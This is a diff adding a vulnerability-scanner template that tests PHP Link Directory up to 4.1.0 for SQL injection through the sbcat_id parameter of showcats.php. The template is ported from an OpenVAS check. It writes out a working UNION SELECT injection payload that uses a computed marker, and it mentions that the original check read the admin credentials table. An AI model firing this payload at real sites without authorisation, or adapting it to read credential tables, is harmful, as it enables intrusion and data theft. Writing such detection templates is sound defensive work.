@@ -1,0 +1,100 @@
+# PHP Link Directory software <= 4.1.0 showcats.php 'sbcat_id' SQL injection (no CVE)
+#
+# showcats.php pastes sbcat_id into a four-column query whose second column is printed into the page.
+#
+# Detection (benign, read-only), in /directory and the web root, QoD 97:
+#   the landing page index.php must carry the product name, then
+#   showcats.php?sbcat_id=-9999 UNION ALL SELECT 1,concat(0x4e4f43544953,<a>*<b>),3,4-- -
+#   makes the database compute the product of two random 6-digit operands; the page must show NOCTIS<a×b>, which
+#   is not in the request, so a page that only echoes the URL cannot produce it. No table is read.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_php_link_directory_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement: computed marker instead of reading the sblnk_admin credentials table.
+uid: 5849193b-b78f-4685-bf19-b84cbaaa4357
+name: "PHP Link Directory software showcats.php sbcat_id SQL injection"
+description: |
+  Tests PHP Link Directory software for SQL injection through the sbcat_id parameter of showcats.php. In /directory
+  and in the web root, once the landing page identifies the product, the test requests showcats.php with an
+  sbcat_id value that appends a UNION query returning a marker with the product of two random numbers computed by
+  the database. The correct product in the page confirms that the database ran the injected expression; the
+  product is not part of the request, so a page that only echoes the URL is not reported. No table is read and
+  nothing is changed.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.25
+tags: [php-link-directory, php, mysql, sqli, union, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-product
+    action: script
+    code: '"" + (m.a * m.b)'
+    store_as: prod
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-landing
+    action: set_var
+    var_name: landing
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/directory", ""]
+      var: dir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: landing-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: landing
+
+  - id: inject-union
+    action: http_request
+    method: GET
+    path: "{{dir}}/showcats.php?sbcat_id=-9999%20UNION%20ALL%20SELECT%201,concat(0x4e4f43544953,{{m.a}}*{{m.b}}),3,4--%20-"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == "" && landing.status == 200 && type_of(landing.body) == "string" && landing.body.contains(">PHP Link Directory software")'
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      if proof == "" && inj.status == 200 && type_of(inj.body) == "string" && egrep("NOCTIS" + prod + "([^0-9]|$)", inj.body) != "" { "UNION result NOCTIS" + prod } else { proof }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: 'NOCTIS'
+    on_match:
+      finding:
+        title: "PHP Link Directory software showcats.php sbcat_id SQL injection"
+        description: "The sbcat_id parameter of showcats.php made the database evaluate an injected expression and print its computed result in the page. The parameter is injectable."
+        remediation: "Upgrade PHP Link Directory software to a release that validates sbcat_id, or restrict access to showcats.php."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "{{proof}} ({{dir}}/showcats.php, sbcat_id parameter)"
+      stop: true
